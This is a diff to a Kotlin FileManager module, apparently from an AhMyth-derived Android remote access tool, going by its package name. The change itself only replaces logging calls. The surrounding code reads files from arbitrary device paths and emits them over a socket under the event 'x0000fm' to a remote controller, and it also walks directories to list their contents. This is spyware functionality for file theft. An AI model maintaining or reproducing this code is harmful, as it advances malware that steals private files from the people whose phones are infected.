@@ -1,6 +1,8 @@
 package ahmyth.mine.king.ahmyth
 
 import android.util.Log
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.BufferedInputStream
@@ -9,13 +11,12 @@ import java.io.FileInputStream
 
 object FileManager {
 
-    private const val TAG = "FileManager"
-
     fun downloadFile(path: String) {
         if (path.isNullOrEmpty()) return
 
         CoroutineScope(Dispatchers.IO).launch {
             try {
+                LogUtils.d("FileManager", "downloadFile", "Downloading file: $path")
                 val file = File(path)
                 if (!file.exists()) return@launch
 
@@ -33,8 +34,9 @@ object FileManager {
 
                 val socket = ConnectionManager.getSocket()
                 socket?.emit("x0000fm", arrayOf(json))
+                LogUtils.i("FileManager", "downloadFile", "File sent: ${file.name}")
             } catch (e: Exception) {
-                Log.e(TAG, "Error downloading file", e)
+                LogUtils.e("FileManager", "downloadFile", "Error downloading file", e)
             }
         }
     }
@@ -45,7 +47,7 @@ object FileManager {
         try {
             val dir = File(path)
             if (!dir.canRead()) {
-                Log.d(TAG, "Cannot read directory: $path")
+                LogUtils.w("FileManager", "walk", "Cannot read directory: $path")
                 return values
             }
 
@@ -68,8 +70,9 @@ object FileManager {
                 fileObj.put("path", file.absolutePath)
                 values.put(fileObj)
             }
+            LogUtils.d("FileManager", "walk", "Directory listing completed: $path, ${values.length()} items")
         } catch (e: Exception) {
-            Log.e(TAG, "Error walking directory", e)
+            LogUtils.e("FileManager", "walk", "Error walking directory", e)
         }
 
         return values
